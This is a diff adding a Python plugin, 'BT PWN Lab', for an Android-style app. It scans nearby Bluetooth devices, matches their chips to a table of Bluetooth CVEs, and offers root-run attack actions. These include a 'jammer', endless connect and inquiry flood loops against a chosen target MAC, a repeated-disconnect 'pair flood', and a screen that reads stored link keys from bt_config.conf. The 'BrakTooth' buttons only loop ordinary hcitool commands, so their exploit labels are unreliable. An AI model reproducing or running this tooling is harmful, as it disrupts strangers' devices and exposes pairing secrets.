@@ -1,0 +1,630 @@
+# ============================================================================
+#  BT PWN Lab — Dolphy plugin
+#  id: bt_pwn_lab | v3.2 | Venice | section BLUETOOTH
+# ============================================================================
+import json
+import time
+import subprocess
+import threading
+
+__id__          = "bt_pwn_lab"
+__name__        = "BT PWN Lab"
+__version__     = "3.2"
+__author__      = "Venice"
+__description__ = "BLE-разведка, джеммер, link keys, база уязвимостей BT-аудио"
+__icon__        = "rounded:bluetooth_searching"
+__permissions__ = ["bluetooth"]
+
+
+# ============================================================================
+#  OUI / чипы
+# ============================================================================
+OUI = {
+    "A4C138": "Telink/Xiaomi", "001A79": "Huawei", "240AC4": "Espressif",
+    "30AEA4": "Espressif", "3C71BF": "Espressif", "7CDFA1": "Espressif",
+    "84F3EB": "Espressif", "8CAAB5": "Espressif", "A4CF12": "Espressif",
+    "AC67B2": "Espressif", "B4E62D": "Espressif", "C44F33": "Espressif",
+    "CC50E3": "Espressif", "D8A01D": "Espressif", "DC4F22": "Espressif",
+    "ECFABC": "Espressif", "F4CFA2": "Espressif", "246F28": "Espressif",
+    "24B2DE": "Espressif", "0059AC": "Nordic", "C0B209": "Nordic",
+    "E98D8C": "Nordic", "F4CE36": "Nordic", "B827EB": "Raspberry Pi",
+    "DCA632": "Raspberry Pi", "E45F01": "Raspberry Pi", "2CCF67": "Raspberry Pi",
+    "98EB6C": "Samsung", "0012FB": "Samsung", "0026BB": "Apple",
+    "3C5AB4": "Google", "F4F5D8": "Google", "94EB2C": "Google",
+}
+
+CHIP_HINTS = {
+    "jieli":    {"oui": ["A4C138"],
+                 "names": ["jl_", "ac69", "ac63", "bt speaker", "s2", "f1", "k1", "mini"],
+                 "uuids": ["0000fe07", "0000ff00", "0000ffe0"],
+                 "note": "Zhuhai JieLi AC69xx/AC63xx"},
+    "bluetrum": {"oui": [], "names": ["ab53", "bt speaker", "bluetrum"],
+                 "uuids": ["0000ff00"], "note": "Bluetrum AB53xx"},
+    "airoha":   {"oui": [], "names": ["airoha"],
+                 "uuids": ["5052494d2dab034169726f6861424c45",
+                           "dc405470a3514a5997d82e2e3b207fbb"],
+                 "note": "Airoha RACE (CVE-2025-2070x)"},
+    "telink":   {"oui": ["A4C138"], "names": ["telink", "tlsr"], "uuids": [],
+                 "note": "Telink TLSR — SweynTooth"},
+    "espressif": {"oui": ["240AC4", "30AEA4", "3C71BF", "7CDFA1", "84F3EB",
+                          "8CAAB5", "A4CF12", "AC67B2", "B4E62D", "C44F33"],
+                  "names": ["esp32", "esp_"], "uuids": [],
+                  "note": "Espressif ESP32 — BrakTooth V1"},
+}
+
+RACE_BLE_UUIDS = ["5052494d2dab034169726f6861424c45",
+                  "dc405470a3514a5997d82e2e3b207fbb"]
+
+
+# ============================================================================
+#  VULNDB
+# ============================================================================
+VULNDB = [
+    ("CVE-2021-34144", "BrakTooth", "V2", 6.5, "Truncated SCO Link Request",
+     ["jieli"], "deadlock", "inq"),
+    ("CVE-2021-31613", "BrakTooth", "V8", 6.5, "Truncated LMP Accepted",
+     ["jieli"], "crash", "inq"),
+    ("CVE-2021-31611", "BrakTooth", "V9", 6.5, "Invalid Setup Complete",
+     ["jieli"], "deadlock", "conn"),
+    ("CVE-2021-31609", "BrakTooth", "V5", 7.5, "LMP Auto Rate Overflow",
+     ["jieli"], "crash", "inq"),
+    ("CVE-2021-34150", "BrakTooth", "V7", 6.5, "LMP DM1 Overflow",
+     ["bluetrum"], "deadlock", "inq"),
+    ("CVE-2021-31610", "BrakTooth", "V12", 7.5, "AU Rand Flooding",
+     ["bluetrum", "jieli"], "crash/deadlock", "inq"),
+    ("CVE-2021-28135", "BrakTooth", "V4", 7.5, "Feature Response Flooding",
+     ["jieli", "espressif", "unknown"], "crash", "inq"),
+    ("CVE-2021-28139", "BrakTooth", "V1", 8.1, "Feature Pages Execution",
+     ["espressif"], "ACE/deadlock", "inq"),
+    ("CVE-2025-20700", "Airoha RACE", "1", 7.1, "Missing Auth for GATT",
+     ["airoha"], "silent connect", "race"),
+    ("CVE-2025-20701", "Airoha RACE", "2", 8.8, "Missing Auth for BR/EDR",
+     ["airoha"], "silent connect", "race"),
+    ("CVE-2025-20702", "Airoha RACE", "3", 8.8, "RACE R/W RAM+Flash",
+     ["airoha"], "dump/ACE", "race"),
+    ("CVE-2019-16336", "SweynTooth", "LLID", 6.1, "Link Layer LLID Deadlock",
+     ["telink"], "deadlock", "conn"),
+    ("CVE-2019-19194", "SweynTooth", "ZeroLTK", 6.1, "Zero LTK Installation",
+     ["telink"], "обход шифрования", "conn"),
+    ("CVE-2019-9506", "KNOB", "1", 8.1, "Key Negotiation of Bluetooth",
+     ["*"], "ключ 1 байт", "knob"),
+    ("CVE-2023-24023", "BLUFFS", "1", 6.8, "Forced Short Key",
+     ["*"], "AiTM", "knob"),
+    ("CVE-2020-9770", "BLESA", "1", 6.5, "BLE Reconnection Spoofing",
+     ["*"], "спуфинг", "conn"),
+    ("CVE-2023-45866", "HID Injection", "1", 7.1, "Unauthenticated HID Injection",
+     ["*"], "инъекция нажатий", "-"),
+]
+
+
+def _vendor(mac):
+    if not mac:
+        return "?"
+    return OUI.get(mac.replace(":", "").upper()[:6], "Unknown")
+
+
+def _vulns_for(chip):
+    return [v for v in VULNDB if "*" in v[5] or chip in v[5]]
+
+
+def _chip_of(name, mac, uuids):
+    n = (name or "").lower()
+    m = (mac or "").replace(":", "").upper()
+    us = [str(u).replace("-", "").lower() for u in (uuids or [])]
+    best, score = None, 0
+    for chip, sig in CHIP_HINTS.items():
+        sc = 0
+        for o in sig["oui"]:
+            if m.startswith(o):
+                sc += 3
+        for k in sig["names"]:
+            if k in n:
+                sc += 2
+        for u in sig["uuids"]:
+            if any(u in x or x in u for x in us):
+                sc += 5
+        if sc > score:
+            best, score = chip, sc
+    return best or "unknown"
+
+
+def _sh(cmd, root=True, timeout=12):
+    full = ("su -c '%s'" % cmd.replace("'", "'\\''")) if root else cmd
+    try:
+        p = subprocess.run(full, shell=True, capture_output=True, timeout=timeout)
+        return (p.stdout or b"").decode("utf-8", "replace") + \
+               (p.stderr or b"").decode("utf-8", "replace")
+    except Exception as e:
+        return "ERR: %s" % e
+
+
+def _has_root():
+    try:
+        return "uid=0" in _sh("id")
+    except Exception:
+        return False
+
+
+def _rssi_label(r):
+    r = int(r)
+    if r >= -55:
+        return "Отличный"
+    if r >= -70:
+        return "Хороший"
+    if r >= -85:
+        return "Слабый"
+    return "Очень слабый"
+
+
+# ============================================================================
+#  ПЛАГИН
+# ============================================================================
+class BtPwnLab(BasePlugin):
+
+    def __init__(self):
+        super().__init__()
+        self.scanning = False
+        self.devices = {}
+        self.selected = None
+        self.filter = "all"
+        self.status = "Готов"
+        self.log_lines = []
+        self.vuln_results = []
+        self.jam_mode = "lescan"
+        self.jam_proc = None
+        self.jam_running = False
+        self.keys_rows = []
+        self.root = False
+        self._last_refresh = 0.0
+
+    # ------------------------------------------------------------ lifecycle
+    def on_plugin_load(self):
+        self.root = _has_root()
+        self.add_module(
+            "BT PWN Lab",
+            "BLE-разведка, джеммер, link keys, уязвимости BT-аудио",
+            "bluetooth_searching",
+            "main",
+            "BLUETOOTH",
+            12,
+        )
+        self.log("Загружено. root=%s" % self.root)
+
+    def on_plugin_unload(self):
+        try:
+            if self.scanning:
+                self.api.bleStopScan(__id__)
+        except Exception:
+            pass
+        self.jam_stop()
+
+    # ------------------------------------------------------------------ log
+    def log(self, msg):
+        line = "%s  %s" % (time.strftime("%H:%M:%S"), msg)
+        self.log_lines.append(line)
+        if len(self.log_lines) > 400:
+            self.log_lines = self.log_lines[-400:]
+
+    # ----------------------------------------------------------------- scan
+    def toggle_scan(self):
+        if self.scanning:
+            try:
+                self.api.bleStopScan(__id__)
+            except Exception:
+                pass
+            self.scanning = False
+            self.status = "Скан остановлен · %d устройств" % len(self.devices)
+            self.log("Скан остановлен")
+        else:
+            self.devices = {}
+            try:
+                self.scanning = bool(self.api.bleStartScan(__id__, self.on_device, 300, 128))
+            except Exception as e:
+                self.scanning = False
+                self.log("bleStartScan err: %s" % e)
+            self.status = "Скан идёт…" if self.scanning else "Скан не стартовал (проверь BT и права)"
+            self.log(self.status)
+        self.refresh()
+
+    def on_device(self, payload):
+        try:
+            d = json.loads(str(payload))
+        except Exception:
+            return
+        mac = d.get("address") or "unknown"
+        if mac == "unknown":
+            return
+        d["vendor"] = _vendor(mac)
+        d["chip"] = _chip_of(d.get("name"), mac, d.get("serviceUuids"))
+        d["vulns"] = _vulns_for(d["chip"])
+        d["race"] = any(str(u).replace("-", "").lower() in RACE_BLE_UUIDS
+                        for u in (d.get("serviceUuids") or []))
+        d["last"] = time.time()
+        self.devices[mac] = d
+        now = time.monotonic()
+        if now - self._last_refresh >= 0.4:
+            self._last_refresh = now
+            self.refresh()
+
+    def set_filter(self, value):
+        self.filter = str(value)
+        self.refresh()
+
+    def visible(self):
+        items = list(self.devices.values())
+        if self.filter == "vuln":
+            items = [d for d in items if d.get("vulns")]
+        elif self.filter == "race":
+            items = [d for d in items if d.get("race")]
+        return sorted(items, key=lambda x: int(x.get("rssi", -127)), reverse=True)
+
+    def open_device(self, d):
+        self.selected = d
+        self.navigate("details")
+
+    def cb_device(self, d):
+        return lambda: self.open_device(d)
+
+    # ---------------------------------------------------------------- vuln
+    def assess_all(self):
+        self.vuln_results = []
+        for d in self.devices.values():
+            for v in d.get("vulns", []):
+                cve, fam, ver, cvss, name, chips, impact, probe = v
+                if d.get("race") and probe == "race":
+                    st = "RACE в эфире"
+                elif d.get("chip") in chips:
+                    st = "ПОДОЗРЕВАЕМ"
+                elif "*" in chips:
+                    st = "протокольная"
+                else:
+                    st = "инфо"
+                self.vuln_results.append({
+                    "mac": d.get("address"), "name": d.get("name") or "(no name)",
+                    "cve": cve, "fam": fam, "name2": name, "cvss": cvss,
+                    "status": st, "impact": impact, "probe": probe,
+                })
+        self.vuln_results.sort(key=lambda x: -x["cvss"])
+        self.log("Оценка: %d записей" % len(self.vuln_results))
+        self.refresh()
+
+    # -------------------------------------------------------------- jammer
+    JAM = {
+        "lescan":       "hcitool -i hci0 lescan --duplicates",
+        "inq":          "hcitool -i hci0 inq --length 8",
+        "inq_fast":     "hcitool -i hci0 inq --length 1",
+        "feature":      "hcitool -i hci0 inq --length 4",
+        "classic":      "hcitool -i hci0 inq",
+        "iscan":        "hciconfig hci0 iscan",
+        "pscan":        "hciconfig hci0 pscan",
+        "reset":        "hciconfig hci0 reset",
+    }
+
+    def set_jam_mode(self, mode):
+        self.jam_mode = str(mode)
+        self.refresh()
+
+    def jam_start(self):
+        if not self.root:
+            self.log("Джеммеру нужен root")
+            return
+        if self.jam_running:
+            return
+        cmd = self.JAM.get(self.jam_mode, self.JAM["lescan"])
+        try:
+            self.jam_proc = subprocess.Popen(
+                ["su", "-c", cmd], stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+            self.jam_running = True
+            self.log("JAM старт: %s" % self.jam_mode)
+        except Exception as e:
+            self.log("JAM err: %s" % e)
+        self.refresh()
+
+    def jam_stop(self):
+        if self.jam_proc is not None:
+            try:
+                self.jam_proc.terminate()
+            except Exception:
+                pass
+        self.jam_proc = None
+        self.jam_running = False
+        _sh("pkill -f 'hcitool'; pkill -f 'hciconfig'")
+        self.log("JAM стоп")
+
+    def braktooth(self, kind):
+        d = self.selected or {}
+        mac = d.get("address")
+        if not mac:
+            return
+        if not self.root:
+            self.log("BrakTooth: нужен root")
+            return
+        if kind == "conn":
+            cmd = "while true; do hcitool -i hci0 cc %s; sleep 0.05; done" % mac
+        else:
+            cmd = "while true; do hcitool -i hci0 inq --length 8; done"
+        try:
+            self.jam_proc = subprocess.Popen(
+                ["su", "-c", cmd], stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
+            self.jam_running = True
+            self.log("BrakTooth %s -> %s" % (kind, mac))
+        except Exception as e:
+            self.log("err: %s" % e)
+        self.refresh()
+
+    def pair_flood(self):
+        mac = (self.selected or {}).get("address")
+        if not mac:
+            return
+        self.log("Pair flood -> %s" % mac)
+        threading.Thread(target=self._pair_worker, args=(mac,), daemon=True).start()
+
+    def _pair_worker(self, mac):
+        for _ in range(12):
+            _sh("hcitool -i hci0 dc %s" % mac)
+            time.sleep(0.4)
+        self.log("Pair flood завершён")
+
+    # ---------------------------------------------------------------- keys
+    def load_keys(self):
+        path = "/data/misc/bluetooth/bt_config.conf"
+        raw = _sh("cat %s" % path)
+        if "ERR" in raw or "No such" in raw:
+            path = "/data/misc/bluedroid/bt_config.conf"
+            raw = _sh("cat %s" % path)
+        rows, cur = [], None
+        for line in raw.splitlines():
+            s = line.strip()
+            if s.startswith("[") and s.endswith("]"):
+                if cur:
+                    rows.append(cur)
+                cur = {"mac": s[1:-1].upper()}
+            elif "=" in s and cur is not None:
+                k, v = s.split("=", 1)
+                cur[k.strip()] = v.strip()
+        if cur:
+            rows.append(cur)
+        self.keys_rows = [{
+            "mac": r.get("mac", ""),
+            "name": r.get("Name") or "(no name)",
+            "key": r.get("LinkKey") or "-",
+            "type": r.get("LinkKeyType") or "-",
+            "vendor": _vendor(r.get("mac", "")),
+        } for r in rows if len(r.get("mac", "").split(":")) == 6]
+        self.log("Link keys: %d" % len(self.keys_rows))
+        self.refresh()
+
+    # -------------------------------------------------------------- helpers
+    def copy_mac(self):
+        mac = (self.selected or {}).get("address")
+        if mac:
+            try:
+                self.api.copyToClipboard(mac)
+            except Exception:
+                pass
+            self.log("Скопировано: %s" % mac)
+
+    def open_vuln(self):
+        self.navigate("vuln")
+
+    def open_jammer(self):
+        self.navigate("jammer")
+
+    def open_keys(self):
+        self.navigate("keys")
+
+    def open_log(self):
+        self.navigate("log")
+
+    def back(self):
+        self.navigate("main")
+
+    def _bar(self, title, right_icon=None, right_cb=None):
+        kids = [ui_text_title(title)]
+        if right_icon:
+            kids.append(ui_icon_button(right_icon, right_cb))
+        return kids
+
+    # ================================================================ SCREENS
+    def screen_main(self, ui, api, state):
+        try:
+            caps = json.loads(str(api.getDevice().btCapabilitiesJson()))
+        except Exception:
+            caps = {}
+        visible = self.visible()
+
+        rows = []
+        for d in visible:
+            name = d.get("name") or "Без имени"
+            sub = "%s · %s dBm · %s" % (d.get("address", ""), d.get("rssi", "?"),
+                                        d.get("chip", "?"))
+            if d.get("vulns"):
+                sub += " · VULN"
+            rows.append(ui.function_row(name, sub, "bluetooth",
+                                        on_click=self.cb_device(d)))
+        if not rows:
+            rows.append(ui.card([
+                ui.icon("bluetooth_searching", 46),
+                ui.text("Устройств пока нет", "titleMedium"),
+                ui.text("Нажми «Старт скана». Нужны Bluetooth и «Устройства поблизости».",
+                        "bodyMedium"),
+            ]))
+
+        return ui.scaffold(
+            title="BT PWN Lab",
+            content=ui.lazy_column([
+                ui.card([
+                    ui.row([
+                        ui.icon("bluetooth", 34),
+                        ui.column([
+                            ui.text("Адаптер", "titleLarge"),
+                            ui.text("root: %s · прокси: %s" % (self.root, "host API"),
+                                    "bodySmall"),
+                        ], spacing=2),
+                    ], spacing=12),
+                    ui.row([
+                        ui.chip("BT вкл" if caps.get("enabled") else "BT выкл",
+                                bool(caps.get("enabled"))),
+                        ui.chip("LE сканер" if caps.get("leScanner") else "нет сканера",
+                                bool(caps.get("leScanner"))),
+                        ui.chip("%d найдено" % len(self.devices), False),
+                    ], spacing=6),
+                    ui.button("Стоп скана" if self.scanning else "Старт скана",
+                              self.toggle_scan, fill_max_width=True),
+                    ui.text(self.status, "bodySmall"),
+                ]),
+                ui.button_group([["all", "Все"], ["vuln", "Уязвимые"],
+                                 ["race", "RACE"]], self.filter, self.set_filter),
+                ui.row([
+                    ui.button("Vuln", self.open_vuln),
+                    ui.button("Jammer", self.open_jammer),
+                    ui.button("Keys", self.open_keys),
+                ], spacing=8),
+                ui.text("%d устройств" % len(visible), "titleMedium"),
+                ui.segmented_list(rows),
+                ui.button("Лог", self.open_log, fill_max_width=True),
+            ], padding=16, spacing=12, fill_max_size=True),
+        )
+
+    def screen_details(self, ui, api, state):
+        d = self.selected or {}
+        name = d.get("name") or "Без имени"
+        mac = d.get("address", "?")
+        rssi = int(d.get("rssi", -127))
+        chip = d.get("chip", "unknown")
+        vulns = d.get("vulns", [])
+
+        vrows = []
+        for v in vulns:
+            cve, fam, ver, cvss, vname, chips, impact, probe = v
+            vrows.append(ui.settings_row("%s %s" % (cve, fam), vname, "bug_report"))
+        if not vrows:
+            vrows = [ui.settings_row("Уязвимости", "чип не определён", "info")]
+
+        return ui.scaffold(
+            title=name,
+            content=ui.lazy_column([
+                ui.row([ui.icon_button("arrow_back", self.back)], spacing=8),
+                ui.card([
+                    ui.icon("bluetooth", 52),
+                    ui.text(name, "headlineSmall"),
+                    ui.text(mac, "bodyMedium"),
+                    ui.linear_progress(max(0, min(100, (rssi + 100))) / 100.0),
+                    ui.text("%d dBm · %s" % (rssi, _rssi_label(rssi)), "titleMedium"),
+                ]),
+                ui.segmented_list([
+                    ui.settings_row("Вендор", d.get("vendor", "?"), "business"),
+                    ui.settings_row("Чип", chip, "memory"),
+                    ui.settings_row("Connectable", "да" if d.get("connectable") else "нет",
+                                    "link"),
+                    ui.settings_row("TX power", str(d.get("txPower", 0)) + " dBm", "sensors"),
+                    ui.settings_row("RACE", "да" if d.get("race") else "нет", "memory"),
+                    ui.settings_row("Тип рекламы", str(d.get("advertisementType", "?")),
+                                    "sensors"),
+                ]),
+                ui.text("Уязвимости", "titleMedium"),
+                ui.segmented_list(vrows),
+                ui.card([
+                    ui.text("Сервисы", "titleMedium"),
+                    ui.log_panel("\n".join([str(x) for x in (d.get("serviceUuids") or [])])
+                                 or "нет", 120),
+                ]),
+                ui.card([
+                    ui.text("Raw advertisement", "titleMedium"),
+                    ui.log_panel(str(d.get("raw", "нет")), 140),
+                ]),
+                ui.row([
+                    ui.button("Копировать MAC", self.copy_mac),
+                    ui.button("Pair flood", self.pair_flood),
+                ], spacing=8),
+                ui.row([
+                    ui.button("BrakTooth inq", lambda: self.braktooth("inq")),
+                    ui.button("BrakTooth conn", lambda: self.braktooth("conn")),
+                ], spacing=8),
+            ], padding=16, spacing=12, fill_max_size=True),
+        )
+
+    def screen_vuln(self, ui, api, state):
+        rows = []
+        for r in self.vuln_results:
+            sub = "%s · %s · CVSS %.1f · %s" % (r["mac"], r["fam"], r["cvss"], r["status"])
+            rows.append(ui.function_row("%s  %s" % (r["cve"], r["name2"]), sub,
+                                        "bug_report"))
+        if not rows:
+            rows.append(ui.card([
+                ui.icon("bug_report", 42),
+                ui.text("Оценка не запускалась", "titleMedium"),
+                ui.text("Сначала просканируй эфир, потом нажми «Оценить всё».", "bodyMedium"),
+            ]))
+        return ui.scaffold(
+            title="Уязвимости",
+            content=ui.lazy_column([
+                ui.row([ui.icon_button("arrow_back", self.back)], spacing=8),
+                ui.button("Оценить всё", self.assess_all, fill_max_width=True),
+                ui.text("%d записей" % len(self.vuln_results), "titleMedium"),
+                ui.segmented_list(rows),
+            ], padding=16, spacing=12, fill_max_size=True),
+        )
+
+    def screen_jammer(self, ui, api, state):
+        return ui.scaffold(
+            title="Jammer",
+            content=ui.lazy_column([
+                ui.row([ui.icon_button("arrow_back", self.back)], spacing=8),
+                ui.card([
+                    ui.text("Режим", "titleLarge"),
+                    ui.button_group(
+                        [["lescan", "LE"], ["inq", "Inquiry"],
+                         ["feature", "V4"], ["classic", "Classic"],
+                         ["iscan", "iscan"], ["reset", "reset"]],
+                        self.jam_mode, self.set_jam_mode),
+                    ui.text("root: %s" % self.root, "bodySmall"),
+                    ui.button("Стоп" if self.jam_running else "Старт", 
+                              self.jam_stop if self.jam_running else self.jam_start,
+                              fill_max_width=True),
+                ]),
+                ui.card([
+                    ui.text("BrakTooth / SweynTooth", "titleLarge"),
+                    ui.text("Работает по выбранному устройству из Scanner → details.",
+                            "bodySmall"),
+                    ui.button("Inquiry flood (V4/V5/V7/V8/V12)",
+                              lambda: self.braktooth("inq"), fill_max_width=True),
+                    ui.button("Conn flood (V9 / SweynTooth LLID)",
+                              lambda: self.braktooth("conn"), fill_max_width=True),
+                ]),
+                ui.card([
+                    ui.text("Adapter", "titleLarge"),
+                    ui.button("hciconfig -a", self.show_adapter, fill_max_width=True),
+                ]),
+            ], padding=16, spacing=12, fill_max_size=True),
+        )
+
+    def show_adapter(self):
+        self.log("--- hciconfig ---")
+        for line in _sh("hciconfig -a").splitlines()[:40]:
+            self.log(line)
+        self.navigate("log")
+
+    def screen_keys(self, ui, api, state):
+        rows = [ui.settings_row(r["name"], "%s · %s" % (r["mac"], r["key"][:24]), "vpn_key")
+                for r in self.keys_rows]
+        if not rows:
+            rows = [ui.settings_row("Нет данных", "нажми «Читать»", "info")]
+        return ui.scaffold(
+            title="Link Keys",
+            content=ui.lazy_column([
+                ui.row([ui.icon_button("arrow_back", self.back)], spacing=8),
+                ui.button("Читать bt_config.conf", self.load_keys, fill_max_width=True),
+                ui.text("%d записей" % len(self.keys_rows), "titleMedium"),
+                ui.segmented_list(rows),
+            ], padding=16, spacing=12, fill_max_size=True),
+        )
+
+    def screen_log(self, ui, api, state):
+        return ui.scaffold(
+            title="Лог",
+            content=ui.lazy_column([
+                ui.row([ui.icon_button("arrow_back", self.back)], spacing=8),
+                ui.log_panel("\n".join(self.log_lines[-200:]) or "пусто", 420),
+            ], padding=16, spacing=12, fill_max_size=True),
+        )
